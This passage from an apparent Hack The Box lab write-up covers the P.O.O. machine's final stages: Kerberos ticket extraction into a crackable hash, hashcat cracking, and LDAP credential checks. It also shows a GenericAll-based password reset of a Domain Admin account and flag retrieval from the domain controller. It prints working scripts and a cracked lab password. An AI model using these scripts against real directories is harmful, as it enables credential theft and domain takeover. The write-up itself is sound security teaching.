+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>python3 - &lt;&lt;<span class="hljs-string">&#x27;PY&#x27;</span>
+import <span class="hljs-built_in">base64</span>
+from pathlib import Path
+from pyasn1.codec.der import decoder
+from impacket.krb5.asn1 import AP_REQ
+
+raw = base64.b64decode(Path(<span class="hljs-string">&#x27;p00_adm_apreq.b64&#x27;</span>).read_text().strip(), validate=True)
+assert len(raw) == 1810
+assert raw[15:17] == b<span class="hljs-string">&#x27;\x01\x00&#x27;</span>
+apreq, remaining = decoder.decode(raw[17:], asn1Spec=AP_REQ())
+assert not remaining
+
+ticket = apreq[<span class="hljs-string">&#x27;ticket&#x27;</span>]
+realm = str(ticket[<span class="hljs-string">&#x27;realm&#x27;</span>])
+spn = <span class="hljs-string">&#x27;/&#x27;</span>.<span class="hljs-built_in">join</span>(str(x) <span class="hljs-keyword">for</span> x <span class="hljs-keyword">in</span> ticket[<span class="hljs-string">&#x27;sname&#x27;</span>][<span class="hljs-string">&#x27;name-string&#x27;</span>])
+etype = int(ticket[<span class="hljs-string">&#x27;enc-part&#x27;</span>][<span class="hljs-string">&#x27;etype&#x27;</span>])
+cipher = ticket[<span class="hljs-string">&#x27;enc-part&#x27;</span>][<span class="hljs-string">&#x27;cipher&#x27;</span>].asOctets()
+
+<span class="hljs-built_in">print</span>(<span class="hljs-string">&#x27;Realm:&#x27;</span>, realm)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">&#x27;SPN:&#x27;</span>, spn)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">&#x27;Encryption type:&#x27;</span>, etype)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">&#x27;Encrypted bytes:&#x27;</span>, len(cipher))
+assert realm.upper() == <span class="hljs-string">&#x27;INTRANET.POO&#x27;</span>
+assert spn.lower() == <span class="hljs-string">&#x27;cyber_audit/intranet.poo:443&#x27;</span>
+assert etype == 23
+
+hashline = (
+    f<span class="hljs-string">&#x27;$krb5tgs$23$*p00_adm${realm}$&#x27;</span>
+    f<span class="hljs-string">&#x27;{spn.replace(&quot;:&quot;, &quot;~&quot;)}*$&#x27;</span>
+    f<span class="hljs-string">&#x27;{cipher[:16].hex()}${cipher[16:].hex()}&#x27;</span>
+)
+Path(<span class="hljs-string">&#x27;p00_adm_tgs23.hash&#x27;</span>).write_text(hashline + <span class="hljs-string">&#x27;\n&#x27;</span>)
+<span class="hljs-built_in">print</span>(<span class="hljs-string">&#x27;HASH_READY&#x27;</span>)
+PY</code></pre></div>
+<p><strong>Observed:</strong> <code>INTRANET.POO</code>, <code>cyber_audit/intranet.poo:443</code>, encryption type <code>23</code>, encrypted bytes <code>1213</code>.</p>
+<hr>
+<h2 id="10-offline-password-recovery-choose-the-right-dictionary"><a href="#10-offline-password-recovery-choose-the-right-dictionary">10. Offline password recovery: choose the right dictionary</a></h2>
+<p>Hashcat mode <strong>13100</strong> is for Kerberos TGS-REP RC4-HMAC.</p>
+<p>On our Kali installation, Hashcat initially failed because there was no OpenCL platform (<code>CL_PLATFORM_NOT_FOUND_KHR</code>). We installed CPU support using PoCL:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">sudo</span> apt install <span class="hljs-attr">-y</span> pocl-opencl-icd ocl-icd-libopencl1 clinfo
+hashcat <span class="hljs-attr">-I</span></code></pre></div>
+<h3 id="rockyou-unsuccessful"><a href="#rockyou-unsuccessful">RockYou: unsuccessful</a></h3>
+<p>We first verified the dictionary contained <strong>14,344,392 lines</strong> and ran one bounded pass:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>hashcat <span class="hljs-attr">-m</span> 13100 <span class="hljs-attr">-a</span> 0 <span class="hljs-attr">-D</span> 1 \
+  p00_adm_tgs23.hash /usr/share/wordlists/rockyou.txt</code></pre></div>
+<p>Result:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Status: Exhausted
+Recovered: 0/1
+Progress: 14344385/14344385</code></pre></div>
+<p>This <strong>disproved only those tested candidates</strong>; it did not disprove the Kerberoasting path.</p>
+<h3 id="keyboard-walk-dictionary-successful"><a href="#keyboard-walk-dictionary-successful">Keyboard-walk dictionary: successful</a></h3>
+<p>The smaller SecLists dictionary had <strong>9,608 candidates</strong>:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">wc</span> <span class="hljs-attr">-l</span> /usr/share/seclists/Passwords/Keyboard-Walks/Keyboard-Combinations.txt
+
+hashcat <span class="hljs-attr">-m</span> 13100 <span class="hljs-attr">-a</span> 0 <span class="hljs-attr">-D</span> 1 \
+  p00_adm_tgs23.hash \
+  /usr/share/seclists/Passwords/Keyboard-Walks/Keyboard-Combinations.txt</code></pre></div>
+<p><strong>Observed:</strong> <code>Status: Cracked</code>, <code>Recovered: 1/1</code>.</p>
+<p>Recovered <code>p00_adm</code> password:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ZQ!5t4r</code></pre></div>
+<p><strong>Lesson:</strong> A narrow wordlist matched to an account&#39;s password style can outperform a much larger generic list. We did not spray logins or run online password guesses.</p>
+<hr>
+<h2 id="11-verify-p00_adm-authentication-to-ad"><a href="#11-verify-p00_adm-authentication-to-ad">11. Verify <code>p00_adm</code> authentication to AD</a></h2>
+<p>The Domain Controller resolved from the compromised Windows host as:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>DC.intranet.poo -&gt; 172.20.128.53</code></pre></div>
+<p>Direct Kali connectivity to that internal IP failed (Kali&#39;s route used <code>eth1</code>, and TCP 88 timed out). We therefore authenticated <strong>through the existing Windows foothold</strong>, which could reach the DC.</p>
+<p>From Evil-WinRM, a simple LDAP bind using the recovered credentials succeeded:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-variable">$pw</span> = <span class="hljs-string">&#x27;ZQ!5t4r&#x27;</span>
+<span class="hljs-keyword">try</span> {
+    <span class="hljs-variable">$entry</span> = <span class="hljs-built_in">New-Object</span> System.DirectoryServices.DirectoryEntry(
+        <span class="hljs-string">&#x27;LDAP://DC.intranet.poo/RootDSE&#x27;</span>,
+        <span class="hljs-string">&#x27;INTRANET\p00_adm&#x27;</span>,
+        <span class="hljs-variable">$pw</span>,
+        [<span class="hljs-type">System.DirectoryServices.AuthenticationTypes</span>]::Secure
+    )
+    <span class="hljs-variable">$entry</span>.RefreshCache(<span class="hljs-selector-tag">@</span>(<span class="hljs-string">&#x27;defaultNamingContext&#x27;</span>))
+    <span class="hljs-built_in">Write-Output</span> <span class="hljs-string">&quot;AUTH_OK=<span class="hljs-variable">$</span>(<span class="hljs-variable">$entry</span>.Properties[&#x27;defaultNamingContext&#x27;].Value)&quot;</span>
+}
+<span class="hljs-keyword">finally</span> {
+    <span class="hljs-variable">$pw</span> = <span class="hljs-variable">$null</span>
+    <span class="hljs-keyword">if</span> (<span class="hljs-variable">$entry</span>) { <span class="hljs-variable">$entry</span>.Dispose() }
+}</code></pre></div>
+<p><strong>Observed:</strong> <code>AUTH_OK=DC=intranet,DC=poo</code>.</p>
+<p>This was the independent, online verification of the credential recovered offline.</p>
+<hr>
+<h2 id="12-use-help-desk-genericall-to-take-over-mr3ks"><a href="#12-use-help-desk-genericall-to-take-over-mr3ks">12. Use Help Desk <code>GenericAll</code> to take over <code>mr3ks</code></a></h2>
+<p><strong>Warning:</strong> This step changes a domain account password. It was performed only on the authorized, isolated HTB domain. Do not use it on systems outside your approved lab scope.</p>
+<p>We now had all prerequisites:</p>
+<ol>
+<li><code>p00_adm</code> credentials verified against AD.</li>
+<li><code>p00_adm</code> was a confirmed member of <code>P00 Help Desk</code>.</li>
+<li>The group had a confirmed explicit <code>GenericAll</code> ACE over <code>mr3ks</code>.</li>
+<li><code>mr3ks</code> was a confirmed member of Domain Admins.</li>
+</ol>
+<p>The successful LDAP password reset was:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-variable">$pw</span> = <span class="hljs-string">&#x27;ZQ!5t4r&#x27;</span>
+<span class="hljs-variable">$auth</span> = [<span class="hljs-type">System.DirectoryServices.AuthenticationTypes</span>]::Secure <span class="hljs-operator">-bor</span>
+        [<span class="hljs-type">System.DirectoryServices.AuthenticationTypes</span>]::Signing <span class="hljs-operator">-bor</span>
+        [<span class="hljs-type">System.DirectoryServices.AuthenticationTypes</span>]::Sealing
+
+<span class="hljs-variable">$target</span> = <span class="hljs-built_in">New-Object</span> System.DirectoryServices.DirectoryEntry(
+    <span class="hljs-string">&#x27;LDAP://DC.intranet.poo/CN=mr3ks,CN=Users,DC=intranet,DC=poo&#x27;</span>,
+    <span class="hljs-string">&#x27;INTRANET\p00_adm&#x27;</span>,
+    <span class="hljs-variable">$pw</span>,
+    <span class="hljs-variable">$auth</span>
+)
+
+<span class="hljs-keyword">try</span> {
+    <span class="hljs-variable">$target</span>.RefreshCache(<span class="hljs-selector-tag">@</span>(<span class="hljs-string">&#x27;sAMAccountName&#x27;</span>))
+    <span class="hljs-built_in">Write-Output</span> <span class="hljs-string">&quot;TARGET=<span class="hljs-variable">$</span>(<span class="hljs-variable">$target</span>.Properties[&#x27;sAMAccountName&#x27;].Value)&quot;</span>
+
+    <span class="hljs-variable">$newPassword</span> = <span class="hljs-string">&#x27;A!9a&#x27;</span> + [<span class="hljs-type">guid</span>]::NewGuid().ToString(<span class="hljs-string">&#x27;N&#x27;</span>)
+    <span class="hljs-built_in">Write-Output</span> <span class="hljs-string">&#x27;STARTING_PASSWORD_RESET&#x27;</span>
+
+    <span class="hljs-variable">$target</span>.Invoke(<span class="hljs-string">&#x27;SetPassword&#x27;</span>, [<span class="hljs-type">object</span>[]]<span class="hljs-selector-tag">@</span>(<span class="hljs-variable">$newPassword</span>))
+    <span class="hljs-variable">$target</span>.CommitChanges()
+
+    <span class="hljs-variable">$global:mr3ksCredential</span> = [<span class="hljs-type">pscredential</span>]::new(
+        <span class="hljs-string">&#x27;INTRANET\mr3ks&#x27;</span>,
+        (<span class="hljs-built_in">ConvertTo-SecureString</span> <span class="hljs-variable">$newPassword</span> <span class="hljs-literal">-AsPlainText</span> <span class="hljs-literal">-Force</span>)
+    )
+    <span class="hljs-built_in">Write-Output</span> <span class="hljs-string">&#x27;PASSWORD_RESET_OK&#x27;</span>
+}
+<span class="hljs-keyword">catch</span> {
+    <span class="hljs-built_in">Write-Output</span> <span class="hljs-string">&quot;RESET_ERROR=<span class="hljs-variable">$</span>(<span class="hljs-variable">$_</span>.Exception.Message)&quot;</span>
+}
+<span class="hljs-keyword">finally</span> {
+    <span class="hljs-variable">$target</span>.Dispose()
+    <span class="hljs-variable">$pw</span> = <span class="hljs-variable">$null</span>
+}</code></pre></div>
+<p>Actual output:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>TARGET=mr3ks
+STARTING_PASSWORD_RESET
+PASSWORD_RESET_OK</code></pre></div>
+<p>We verified the newly generated password by authenticating as <code>mr3ks</code> to LDAP:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>MR3KS_AUTH_OK=DC=intranet,DC=poo</code></pre></div>
+<p><strong>Important implementation detail:</strong> Evil-WinRM hung when we used interactive <code>Read-Host -AsSecureString</code>. The working version avoided the interactive prompt. The new random <code>mr3ks</code> password was held in <code>$mr3ksCredential</code> in the current PowerShell session; reconnecting would lose that variable.</p>
+<hr>
+<h2 id="13-verify-domain-controller-access-and-recover-flag-5"><a href="#13-verify-domain-controller-access-and-recover-flag-5">13. Verify Domain Controller access and recover Flag 5</a></h2>
+<p>Using the newly authenticated Domain Admin credentials, we mounted the DC&#39;s administrative share:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">New-PSDrive</span> <span class="hljs-literal">-Name</span> DCFLAG `
+  <span class="hljs-literal">-PSProvider</span> FileSystem `
+  <span class="hljs-literal">-Root</span> <span class="hljs-string">&#x27;\\DC.intranet.poo\C$&#x27;</span> `
+  <span class="hljs-literal">-Credential</span> <span class="hljs-variable">$mr3ksCredential</span></code></pre></div>
+<p>The actual share-access check returned:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>DC_ADMIN_SHARE_ACCESS_OK</code></pre></div>
+<p>The <code>Administrator</code> desktop on the DC contained only <code>desktop.ini</code>, so we did not invent a flag path. We listed existing profiles under <code>DCFLAG:\Users</code> and found:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>\\DC.intranet.poo\C$\Users\mr3ks\Desktop\flag.txt</code></pre></div>
+<p>Finally:</p>
+<div class="code"><div class="bar"><span>powershell</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">Get-Content</span> <span class="hljs-string">&#x27;DCFLAG:\Users\mr3ks\Desktop\flag.txt&#x27;</span></code></pre></div>
+<p>Actual output:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>POO{REDACTED}</code></pre></div>
+<p><strong>Flag 5 recovered — 5/5 complete.</strong></p>
+<hr>
+<h2 id="14-what-was-tested-but-did-not-solve-the-machine"><a href="#14-what-was-tested-but-did-not-solve-the-machine">14. What was tested but did <strong>not</strong> solve the machine?</a></h2>
+<p>These dead ends are worth remembering so you do not repeat them on a similar target:</p>
+<div class="table" tabindex="0"><table><thead><tr><th>Attempt / observation</th><th>What we actually learned</th></tr></thead><tbody><tr><td><code>xp_cmdshell</code> reading <code>web.config</code></td><td>Access denied under the SQL Server service identity; Python external scripting was the distinct execution boundary.</td></tr><tr><td>PrintSpoofer executable staging</td><td>Defender blocked or quarantined staging. The exploit primitive itself was <strong>not</strong> successfully tested.</td></tr><tr><td><code>gpresult /scope computer /r</code></td><td>Access denied for the SQL service identity.</td></tr><tr><td>Default Servers Policy <code>GptTmpl.inf</code></td><td>Contained only header information.</td></tr><tr><td>GPO startup and shutdown script directories</td><td>Empty.</td></tr><tr><td><code>Registry.pol</code></td><td>Successfully parsed 279 entries; output centered on firewall configuration, without a useful account secret in the inspected entries.</td></tr><tr><td><code>quser</code>, <code>cmdkey /list</code>, process-owner checks</td><td>No relevant active interactive session or saved service-context credentials found.</td></tr><tr><td>RockYou password search</td><td>Exhausted its tested candidates; no match.</td></tr><tr><td>Direct Kali Kerberos request to <code>172.20.128.53</code></td><td>Timed out due to routing/connectivity, not evidence of bad credentials.</td></tr><tr><td>Evil-WinRM interactive <code>Read-Host -AsSecureString</code></td><td>Hung; a noninteractive script worked.</td></tr><tr><td>Reusing a malfunctioning linked SQL session</td><td>Produced misleading repeated output; reconnecting and fresh marker queries fixed result reliability.</td></tr></tbody></table></div>
+<hr>
+<h2 id="15-reusable-solving-methodology"><a href="#15-reusable-solving-methodology">15. Reusable solving methodology</a></h2>
+<ol>
+<li><strong>Map services and exposed artifacts.</strong> Enumerate what is present before attempting an exploit.</li>
+<li><strong>Track the exact identity at every stage.</strong> <code>external_user</code>, <code>internal_user</code>, <code>sa</code>, <code>MSSQL$POO_PUBLIC</code>, local <code>Administrator</code>, <code>COMPATIBILITY$</code>, <code>p00_adm</code>, and <code>mr3ks</code> were different security principals.</li>
+<li><strong>Follow trust boundaries.</strong> Linked-server credential mapping, file ACLs, IIS authentication, local Windows authentication, Kerberos service tickets, and AD object ACLs were separate boundaries.</li>
+<li><strong>Choose the smallest discriminating test.</strong> An identity check, result marker, targeted SPN query, or single credential verification can prove more than another wide scan.</li>
+<li><strong>Treat failure precisely.</strong> A blocked file read does not mean another identity cannot read it; an AV quarantine does not prove a local escalation works; a network timeout does not invalidate a password.</li>
+<li><strong>Bound offline searches.</strong> Count candidates, choose a specific dictionary, record cost and stop condition, and verify matches.</li>
+<li><strong>Confirm success from real outputs.</strong> We did not claim the fifth flag until <code>Get-Content</code> actually returned it from the Domain Controller.</li>
+</ol>
+<h2 id="conclusion"><a href="#conclusion">Conclusion</a></h2>
+<p>P.O.O. was solved by connecting several smaller weaknesses:</p>
+<p><strong>Metadata disclosure → exposed SQL credentials → unsafe linked-server trust → SQL external execution → protected configuration disclosure → password reuse → IPv6 WinRM Administrator access → Kerberoasting → AD <code>GenericAll</code> abuse → Domain Controller administrative access.</strong></p>
+<p>The transferable lesson is to ask at every step: <strong>Which identity do I control, what can it reach, and what one observation would prove the next privilege transition?</strong></p>
+<hr>
+<p><em>Evidence-backed writeup compiled from the actual HTB P.O.O. lab commands and outputs. All five flag values were observed on the active instance.</em></p>
+</div>
+<nav class="pager" aria-label="More from this section"><span></span><a href="/portfolio/writeups/htb-dante/"><small>Next</small>Dante</a></nav></article>
+</main>
+<footer><p>Raja Haiqal</p><p><a href="https://github.com/Ha1qal">GitHub</a><a href="https://www.linkedin.com/in/raja-haiqal">LinkedIn</a><a href="/portfolio/feed.xml">RSS</a></p></footer>
+</body>
+</html>
